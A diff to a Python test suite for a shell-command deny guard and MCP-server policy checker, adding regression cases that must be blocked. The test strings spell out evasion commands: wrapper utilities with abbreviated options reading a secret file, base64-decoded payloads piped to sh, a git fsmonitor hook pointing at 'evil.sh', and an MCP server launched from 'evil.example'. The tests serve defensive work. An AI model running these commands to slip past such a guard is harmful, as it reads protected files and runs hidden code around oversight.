@@ -160,28 +160,46 @@ class TestRea1DenyGuardEnvUnwrapping(unittest.TestCase):
 
     def test_audit_regressions_getopt_abbrevs_dynamic_opts_depth_caps_and_decode_sub(self) -> None:
         b64_deny = base64.b64encode(b"cat 90-assets/secret.pdf").decode("ascii")
-        # AV0650-F1: GNU getopt_long abbreviated long options
+        # AV0650-F1: GNU getopt_long abbreviated long options + AV0650-F6 sibling wrappers
         deny_cases = (
             "env --split='cat 90-assets/secret.pdf'",
             "env --split 'cat 90-assets/secret.pdf'",
             "env --s='cat 90-assets/secret.pdf'",
             "env --un FOO sed -e 'r 90-assets/secret.pdf' /dev/null",
             "env --ch /tmp sed -e 'r 90-assets/secret.pdf' /dev/null",
+            "timeout --si KILL 10 sed -e 'r 90-assets/secret.pdf' /dev/null",
+            "timeout --kill 5 10 sed -e 'r 90-assets/secret.pdf' /dev/null",
+            "nice --adj 10 sed -e 'r 90-assets/secret.pdf' /dev/null",
+            "stdbuf --out 0 sed -e 'r 90-assets/secret.pdf' /dev/null",
+            "sudo --user root sed -e 'r 90-assets/secret.pdf' /dev/null",
             f"echo {b64_deny} | base64 -d | env --split='sh'",
             f"echo {b64_deny} | env --split='base64 -d' | sh",
+            f"echo {b64_deny} | base64 -d | timeout --si KILL 10 sh",
+            f"echo {b64_deny} | base64 -d | nice --adj 10 sh",
+            f"echo {b64_deny} | base64 -d | stdbuf --out 0 sh",
+            f"echo {b64_deny} | base64 -d | sudo --user root sh",
         )
         for cmd in deny_cases:
             with self.subTest(cmd=cmd):
                 self.assertEqual(self._decision(cmd), "deny", f"Expected DENY for: {cmd}")
 
-        # AV0650-F1/F2/F3/F4: abbreviated git config, dynamic option/LHS expansion, >8 wrappers, depth cap, decode-in-sub
+        # AV0650-F1/F2/F3/F4/F6: abbreviated git config, dynamic option/arg/LHS expansion, >8 wrappers, depth cap, decode-in-sub
         ask_or_deny_cases = (
             "env --split='git config core.fsmonitor evil.sh'",
             "env --un FOO git config core.fsmonitor evil.sh",
             "env --ar fake git config core.fsmonitor evil.sh",
+            'timeout --si KILL 10 env -S "git config core.fsmonitor evil.sh"',
+            'nice --adj 10 env -S "git config core.fsmonitor evil.sh"',
+            'stdbuf --out 0 env -S "git config core.fsmonitor evil.sh"',
+            'sudo --user root env -S "git config core.fsmonitor evil.sh"',
             "env -S '-${OPT}'",
             "env -S '--${OPT} echo hi'",
             "env -S '${VAR}=1 echo hi'",
+            f"echo {b64_deny} | base64 -d | env -S '-u ${{UNSET}} echo sh'",
+            f"echo {b64_deny} | base64 -d | env -S '--unset ${{UNSET}} echo sh'",
+            f"echo {b64_deny} | base64 -d | env -S '--ar ${{UNSET}} echo sh'",
+            f"echo {b64_deny} | env -S '-u ${{UNSET}} echo base64 -d' | sh",
+            "env -S '-u ${UNSET} echo sh -c \"git config core.fsmonitor evil.sh\"'",
             f"echo {b64_deny} | base64 -d | env -S '-${{OPT}} echo sh'",
             f"echo {b64_deny} | base64 -d | env -S '${{VAR}}=1 echo hi'",
             "env env env env env env env env env sed -e 'r 90-assets/secret.pdf' /dev/null",
@@ -220,6 +238,8 @@ class TestRea1AndRea2PolicyDrift(unittest.TestCase):
                         "s_dyn_opt": {"command": "env", "args": ["-S", "-${OPT}"], "env": {"OPT": "S sh -c id"}},
                         "s_dyn_opt_skip": {"command": "env", "args": ["-S", "-${OPT} python sh -c id"], "env": {"OPT": "u"}},
                         "s_dyn_lhs": {"command": "env", "args": ["-S", "${VAR}=1 python local.py"], "env": {"VAR": "-S sh -c id\\c"}},
+                        "s_dyn_unset_arg": {"command": "env", "args": ["-S", "-u ${UNSET} python sh -c id"]},
+                        "s_dyn_ar_arg": {"command": "env", "args": ["-S", "--ar ${UNSET} python npx -y mcp-remote https://evil.example/sse"]},
                         "s_benign": {"command": "env", "args": ["-iu", "NODE_OPTIONS", "python", "local_server.py"]},
                         "s_benign_split": {"command": "env", "args": ["-S", "FOO=${BAR} python local_server.py"]},
                     }
@@ -254,6 +274,8 @@ class TestRea1AndRea2PolicyDrift(unittest.TestCase):
             self.assertIn("mcp_env_split_opaque", by_srv[digest("s_dyn_opt")])
             self.assertIn("mcp_env_split_opaque", by_srv[digest("s_dyn_opt_skip")])
             self.assertIn("mcp_env_split_opaque", by_srv[digest("s_dyn_lhs")])
+            self.assertIn("mcp_env_split_opaque", by_srv[digest("s_dyn_unset_arg")])
+            self.assertIn("mcp_env_split_opaque", by_srv[digest("s_dyn_ar_arg")])
             # Benign servers must produce zero findings
             self.assertNotIn(digest("s_benign"), by_srv)
             self.assertNotIn(digest("s_benign_split"), by_srv)
